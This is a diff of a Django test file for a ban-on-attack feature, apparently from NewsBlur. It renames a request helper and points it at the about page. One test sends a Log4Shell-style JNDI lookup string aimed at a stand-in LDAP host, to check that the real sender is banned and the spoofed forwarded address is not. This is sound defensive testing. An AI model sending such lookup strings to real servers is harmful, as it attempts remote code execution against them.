@@ -222,9 +222,9 @@ class Test_BannedAddress(TestCase):
         ]
         self.addCleanup(AttackDetector().redis.delete, *keys)
 
-    def _front_page(self, address, **query):
+    def _about_page(self, address, **query):
         return self.client.get(
-            reverse("index"), query, HTTP_HOST="www.newsblur.com", HTTP_X_FORWARDED_FOR=address
+            reverse("about"), query, HTTP_HOST="www.newsblur.com", HTTP_X_FORWARDED_FOR=address
         )
 
     def test_scim_requests_alone_are_left_out_of_the_ban_check(self):
@@ -242,8 +242,8 @@ class Test_BannedAddress(TestCase):
         self.assertEqual((scim.status_code, scim["Content-Type"]), (401, "application/scim+json"))
 
     def test_a_ban_follows_the_sender_and_not_the_address_it_supplied(self):
-        attack = self._front_page("%s, %s" % (self.SUPPLIED, self.SENDER), q="${jndi:ldap://example.test/a}")
+        attack = self._about_page("%s, %s" % (self.SUPPLIED, self.SENDER), q="${jndi:ldap://example.test/a}")
         self.assertEqual(attack.status_code, 403)
 
-        self.assertEqual(self._front_page(self.SENDER).status_code, 403)
-        self.assertEqual(self._front_page(self.SUPPLIED).status_code, 200)
+        self.assertEqual(self._about_page(self.SENDER).status_code, 403)
+        self.assertEqual(self._about_page(self.SUPPLIED).status_code, 200)
